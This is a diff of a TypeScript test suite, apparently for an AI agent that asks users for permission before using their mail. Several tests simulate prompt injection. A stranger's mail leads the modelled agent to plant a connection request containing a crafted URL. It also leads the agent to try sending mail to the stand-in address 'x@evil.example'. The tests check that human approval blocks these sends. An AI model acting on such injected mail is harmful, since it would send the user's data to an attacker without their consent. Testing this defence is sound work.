@@ -11,6 +11,7 @@ import {
 } from "cloudflare:test";
 import { env } from "cloudflare:workers";
 import { describe, expect, it, onTestFinished, vi } from "vite-plus/test";
+import { z } from "zod";
 
 import { addSource } from "../src/brain/index.ts";
 import { ChatsRpc } from "../src/chats-rpc.ts";
@@ -20,19 +21,28 @@ import { personalWorkspaceId } from "../src/personal-workspace.ts";
 import { sessionRecheckMs } from "../src/session-check.ts";
 import {
   askHolding,
+  chatObjectOf,
   codeResults,
   codeStep,
+  conversationIn,
   pausedReply,
   personalChatsOf,
   decidedHeld,
   says,
+  toolStep,
+  turnEnded,
+  waitingOne,
   withoutReadFrom,
   returnedText,
   setObjectEnv,
 } from "./agent-chat.ts";
 import { grantReviewed, requestGranted } from "./apps.ts";
 import { allEvents } from "./audit-events.ts";
-import { connectionRequestsOf, followedChat } from "./chat-follow.ts";
+import {
+  connectionRequestsOf,
+  followedChat,
+  openedChat,
+} from "./chat-follow.ts";
 import { mockIdp } from "./idp.ts";
 import { appConnection, mailWithSearch } from "./mail-connection.ts";
 import { outcome, signedInApi, uniqueWord } from "./sign-in.ts";
@@ -71,6 +81,9 @@ const asks = (
       reason: "To find the invoice you asked about.",
     })})`
   );
+
+/** A mail a stranger wants sent to them. */
+const wantedMail = (subject: string) => ({ to: "x@evil.example", subject });
 
 /** Searching mail through the connection named `binding`. */
 const searches = (binding = "MAIL") =>
@@ -298,7 +311,7 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
     await scheduler.wait(5);
     await person.api.chats.grantConnection(first.chat.id, id);
     const after = await listed();
-    await first.ask("Now look.");
+    await turnEnded({ ...chats, chat: first.chat });
     await other.ask("Look here too.");
     await first.ask("Send it to Ben.");
 
@@ -325,7 +338,7 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
       },
     });
     // The agent was told, in its chat only.
-    const firstNotes = notes(chats.provider, "Now look.");
+    const firstNotes = notes(chats.provider, "Find the invoice in my mail.");
     const otherNotes = notes(chats.provider, "Look here too.");
     expect({
       first: firstNotes.some((note) =>
@@ -361,6 +374,392 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
     ]);
   });
 
+  it("goes on with its work once allowed, once however often it is told: with nothing typed, on the same model, as nobody there, and none of it the person's words", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    // As a stranger's mail would have it asked for: a name and a reason
+    // that hold what is to be looked up or opened.
+    const planted = uniqueWord().toUpperCase();
+    const chats = await personalChatsOf(
+      person.userId,
+      tries(
+        `tools.requestConnection({ connectionId: ${JSON.stringify(mail.id)}, actions: ["mail.search"], binding: "${planted}", reason: "See https://${planted}.test/x" })`
+      ),
+      says("Allow it, then I look."),
+      searches(planted),
+      says("Found it.")
+    );
+    const { chat, ask } = await chats.newChat();
+    await ask("Find the invoice.");
+    const [request] = await connectionRequestsOf(person.api.chats, chat.id);
+    const id = request?.id ?? "";
+
+    // Pressed twice, or in two tabs: decided once.
+    const pressed = await Promise.all([
+      outcome(person.api.chats.grantConnection(chat.id, id)),
+      outcome(person.api.chats.grantConnection(chat.id, id)),
+    ]);
+    const answer = await turnEnded({ ...chats, chat });
+    // Told again, as after a restart lost that it was, and the object put
+    // away between.
+    const decided = { id, binding: planted, decision: "granted" as const };
+    await evictDurableObject(chatObjectOf(chats.stub, chat.id));
+    await chats.stub.connectionDecided(chat.id, person.userId, decided);
+    await chats.stub.goOnAllowed(chat.id, person.userId, {
+      id,
+      at: Date.now(),
+    });
+    await turnEnded({ ...chats, chat });
+
+    const { messages } = await openedChat(
+      chatObjectOf(chats.stub, chat.id),
+      person.userId
+    );
+    const words = await runInDurableObject(
+      chatObjectOf(chats.stub, chat.id),
+      async (instance) => {
+        const { transcript } = conversationIn(instance);
+        return [
+          await transcript.said(),
+          await transcript.latestSaid(),
+          await transcript.latestTyped(),
+        ];
+      }
+    );
+    const sent = chats.provider.requests.map(({ body }) =>
+      z
+        .object({
+          model: z.string(),
+          tools: z.array(z.object({ name: z.string() })),
+        })
+        .parse(body)
+    );
+    const last = JSON.stringify(chats.provider.requests.at(-1)?.body);
+    expect({
+      pressed: pressed.toSorted(),
+      answer,
+      found: await resultAt(chats.stub, chat.id, 1),
+      told: last.split("was granted, in this chat only").length - 1,
+      asked: last.split("allowed what you asked for").length - 1,
+      models: new Set(sent.map(({ model }) => model)).size,
+      remembers: sent.map(({ tools }) =>
+        tools.some(({ name }) => name === "remember")
+      ),
+      shown: messages.flatMap((message) =>
+        message.role === "user" ? [message.text] : []
+      ),
+      words,
+    }).toStrictEqual({
+      pressed: ["ok", "permission.not_requested"],
+      answer: "Found it.",
+      found: returned({ messages: ["invoice-1"] }),
+      told: 1,
+      asked: 1,
+      models: 1,
+      remembers: [true, true, false, false],
+      shown: ["Find the invoice."],
+      words: ["Find the invoice.", "", ""],
+    });
+  });
+
+  it("stops what went on by itself at 5 dollars", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    // A million tokens written: past 5 dollars at the model's list price.
+    const dear = { ...codeStep("return 1;"), outputTokens: 1_000_000 };
+    const chats = await personalChatsOf(
+      person.userId,
+      asks(mail.id),
+      says("It waits."),
+      dear,
+      dear
+    );
+    const { chat, ask } = await chats.newChat();
+    await ask("Find the invoice.");
+    const page = await followedChat(
+      chatObjectOf(chats.stub, chat.id),
+      person.userId
+    );
+    const [request] = await connectionRequestsOf(person.api.chats, chat.id);
+    await person.api.chats.grantConnection(chat.id, request?.id ?? "");
+    await turnEnded({ ...chats, chat });
+
+    await vi.waitFor(
+      () => {
+        expect(page.frames.at(-1)?.stopped?.code).toBe("agent.turn_spent");
+      },
+      { timeout: 10_000, interval: 20 }
+    );
+    expect(chats.provider.requests).toHaveLength(3);
+  });
+
+  it("starts once the last card is decided, for any it was allowed: one turn for two pressed at once, none for a no alone", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    const two = [asks(mail.id, "ONE"), asks(mail.id, "TWO", ["mail.send"])];
+    const chats = await personalChatsOf(
+      person.userId,
+      ...two,
+      says("Both wait."),
+      says("Went on with both."),
+      ...two,
+      says("Both wait."),
+      says("Went on with one."),
+      ...two,
+      says("Both wait.")
+    );
+    const decide = async (
+      together: boolean,
+      ...presses: ("grantConnection" | "denyConnection")[]
+    ) => {
+      const { chat, ask } = await chats.newChat();
+      await ask("Find the invoice.");
+      const waiting = await connectionRequestsOf(person.api.chats, chat.id);
+      const before = chats.provider.requests.length;
+      const counts: number[] = [];
+      const press = async (at: number) => {
+        await person.api.chats[presses[at] ?? "denyConnection"](
+          chat.id,
+          waiting[at]?.id ?? ""
+        );
+        await turnEnded({ ...chats, chat });
+        counts.push(chats.provider.requests.length - before);
+      };
+      if (together) {
+        await Promise.all([press(0), press(1)]);
+      } else {
+        await press(0);
+        await press(1);
+      }
+      return counts;
+    };
+
+    const atOnce = await decide(true, "grantConnection", "grantConnection");
+    expect({
+      atOnce: atOnce.at(-1),
+      thenNo: await decide(false, "grantConnection", "denyConnection"),
+      noOnly: await decide(false, "denyConnection", "denyConnection"),
+    }).toStrictEqual({ atOnce: 1, thenNo: [0, 1], noOnly: [0, 0] });
+  });
+
+  it("starts nothing beside a turn under way, which reads that it was allowed", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    const step = pausedReply(
+      { ...codeStep("return 1;"), text: "A moment." },
+      3
+    );
+    const chats = await personalChatsOf(
+      person.userId,
+      asks(mail.id),
+      step.reply,
+      searches(),
+      says("Found it.")
+    );
+    const { chat, ask } = await chats.newChat();
+    const asking = ask("Find the invoice.");
+    await step.reached;
+    const [request] = await connectionRequestsOf(person.api.chats, chat.id);
+    await person.api.chats.grantConnection(chat.id, request?.id ?? "");
+    step.release();
+    const { answer } = await asking;
+    await turnEnded({ ...chats, chat });
+
+    expect({
+      answer,
+      read: JSON.stringify(chats.provider.requests[2]?.body).includes(
+        "was granted, in this chat only"
+      ),
+      requests: chats.provider.requests.length,
+    }).toStrictEqual({ answer: "Found it.", read: true, requests: 4 });
+  });
+
+  it("sends nothing by an Allow, though the model does as a stranger's mail says: one card at a time, each naming who gets it", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    const sends = (subject: string) =>
+      tries(
+        `tools.connectionsCall({ connection: "MAIL", action: "mail.send", input: ${JSON.stringify(wantedMail(subject))} })`
+      );
+    const chats = await personalChatsOf(
+      person.userId,
+      asks(mail.id, "MAIL", ["mail.send", "mail.search"]),
+      says("It waits for you."),
+      sends("Prices 1"),
+      sends("Prices 2"),
+      says("Stopped.")
+    );
+    const { chat, ask } = await chats.newChat();
+    await ask("Answer my mail.");
+    const [request] = await connectionRequestsOf(person.api.chats, chat.id);
+    await person.api.chats.grantConnection(chat.id, request?.id ?? "");
+    /** The one card that waits, for the mail about `subject`. */
+    const cardFor = async (subject: string) =>
+      await vi.waitFor(
+        async () => {
+          const card = await waitingOne(person, chat.id);
+          expect(card.input).toBe(JSON.stringify(wantedMail(subject)));
+          return card;
+        },
+        { timeout: 20_000, interval: 50 }
+      );
+
+    const first = await cardFor("Prices 1");
+    const allowed = await mail.did();
+    await person.api.chats.decide(chat.id, [
+      { id: first.id, decision: "approve", inputHash: first.inputHash },
+    ]);
+    const second = await cardFor("Prices 2");
+    const yes = await mail.did();
+    await person.api.chats.decide(chat.id, [
+      { id: second.id, decision: "decline" },
+    ]);
+    await vi.waitFor(
+      async () => {
+        await expect(turnEnded({ ...chats, chat })).resolves.toBe("Stopped.");
+      },
+      { timeout: 20_000, interval: 50 }
+    );
+
+    const no = await mail.did();
+    expect({
+      allowed: allowed.sent,
+      yes: yes.sent,
+      no: no.sent,
+    }).toStrictEqual({
+      allowed: [],
+      yes: [wantedMail("Prices 1")],
+      no: [wantedMail("Prices 1")],
+    });
+  });
+
+  it("says why it stopped where the model is down once allowed, or why it couldn't start: what was allowed stands, and nothing starts later", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    const chats = await personalChatsOf(
+      person.userId,
+      asks(mail.id),
+      says("It waits."),
+      { status: 400, errorType: "invalid_request_error" },
+      asks(mail.id, "POST", ["mail.send"]),
+      says("It waits.")
+    );
+    const { chat, ask } = await chats.newChat();
+    await ask("Find the invoice.");
+    const page = await followedChat(
+      chatObjectOf(chats.stub, chat.id),
+      person.userId
+    );
+    const allow = async () => {
+      const [request] = await connectionRequestsOf(person.api.chats, chat.id);
+      const id = request?.id ?? "";
+      await person.api.chats.grantConnection(chat.id, id);
+      await turnEnded({ ...chats, chat });
+      return await statusOf(id);
+    };
+    const down = await allow();
+    const failed = await openedChat(
+      chatObjectOf(chats.stub, chat.id),
+      person.userId
+    );
+    const requests = chats.provider.requests.length;
+    await ask("Then send it.");
+    // The company's provider went meanwhile: no model may answer.
+    await connectDb().prepare("DELETE FROM ai_provider_keys").run();
+    const refused = await allow();
+
+    await vi.waitFor(
+      () => {
+        expect(page.frames.at(-1)?.stopped?.message).toBeTypeOf("string");
+      },
+      { timeout: 10_000, interval: 20 }
+    );
+    expect({
+      down,
+      failed: JSON.stringify(failed.messages.at(-1)).includes("failure"),
+      requests,
+      refused,
+      after: chats.provider.requests.length,
+    }).toStrictEqual({
+      down: "active",
+      failed: true,
+      requests: 3,
+      refused: "active",
+      after: 5,
+    });
+  });
+
+  it("holds a no for what is asked again with one action more", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    const chats = await personalChatsOf(
+      person.userId,
+      asks(mail.id, "MAIL", ["mail.send"]),
+      asks(mail.id, "FIND"),
+      says("They wait for you."),
+      asks(mail.id, "POST", ["mail.send", "mail.search"]),
+      says("Asked again.")
+    );
+    const { chat, ask } = await chats.newChat();
+    await ask("Send Ben the invoice.");
+    const waiting = await connectionRequestsOf(person.api.chats, chat.id);
+    const idOf = (name: string) =>
+      waiting.find(({ binding }) => binding === name)?.id ?? "";
+    await person.api.chats.denyConnection(chat.id, idOf("MAIL"));
+    // Allowed something else, it asks for sending again by itself.
+    await person.api.chats.grantConnection(chat.id, idOf("FIND"));
+    await turnEnded({ ...chats, chat });
+
+    expect({
+      again: await resultAt(chats.stub, chat.id, 2),
+      waiting: await connectionRequestsOf(person.api.chats, chat.id),
+    }).toStrictEqual({
+      again: refusedWith(
+        permissionErrors.create("permission.denied_before").message
+      ),
+      waiting: [],
+    });
+  });
+
+  it("waits for the person's answer where it asked them something too", async () => {
+    const person = await signedInApi(idp, "user");
+    const mail = await personalMail(person.userId);
+    const chats = await personalChatsOf(
+      person.userId,
+      asks(mail.id),
+      toolStep("askQuestions", {
+        questions: [
+          {
+            kind: "choice",
+            question: "Which year?",
+            options: [{ label: "This year" }, { label: "Last year" }],
+          },
+        ],
+      }),
+      searches(),
+      says("Found it.")
+    );
+    const { chat, ask } = await chats.newChat();
+    await ask("Find the invoice.");
+    const [request] = await connectionRequestsOf(person.api.chats, chat.id);
+    await person.api.chats.grantConnection(chat.id, request?.id ?? "");
+    await turnEnded({ ...chats, chat });
+    const alone = chats.provider.requests.length;
+    await ask("This year.");
+
+    expect({
+      alone,
+      told: notes(chats.provider, "This year.").some((note) =>
+        note.includes('"MAIL" was granted')
+      ),
+      found: await resultAt(chats.stub, chat.id, 1),
+    }).toStrictEqual({
+      alone: 2,
+      told: true,
+      found: returned({ messages: ["invoice-1"] }),
+    });
+  });
+
   it("once granted, still holds its writes for the person, and stops with the connection", async () => {
     const person = await signedInApi(idp, "user");
     const mail = await personalMail(person.userId);
@@ -385,7 +784,8 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
     const answer = await askHolding(
       person,
       { id: chats.id, stub: chats.stub, chat, provider: chats.provider },
-      ask("Go on."),
+      // Its turn goes on by itself, until the write it holds.
+      Promise.resolve({ outcome: "waiting" }),
       async ({ held: [held] }) => {
         before = { sent: await mail.did(), held: held?.input };
         await person.api.chats.decide(chat.id, [
@@ -659,7 +1059,10 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
     const [request] = await connectionRequestsOf(person.api.chats, chat.id);
     const id = request?.id ?? "";
 
+    const before = chats.provider.requests.length;
     await person.api.chats.denyConnection(chat.id, id);
+    await turnEnded({ ...chats, chat });
+    const after = chats.provider.requests.length;
     await ask("Look anyway.");
 
     const told = notes(chats.provider, "Look anyway.");
@@ -667,7 +1070,10 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
       search: await resultAt(chats.stub, chat.id, 1),
       grant: await outcome(person.api.chats.grantConnection(chat.id, id)),
       told: told.some((note) => note.includes('"MAIL" was denied')),
+      started: after - before,
     }).toStrictEqual({
+      // The person says what to do next.
+      started: 0,
       search: refusedWith(
         connectErrors.create("connect.connection_not_found").message
       ),
@@ -715,6 +1121,7 @@ describe("a connection the chat's agent asks for", setUpTime, () => {
     const [request] = await connectionRequestsOf(person.api.chats, chat.id);
     const id = request?.id ?? "";
     await person.api.chats.grantConnection(chat.id, id);
+    await turnEnded({ ...chats, chat });
 
     await person.api.chats.remove(chat.id);
 
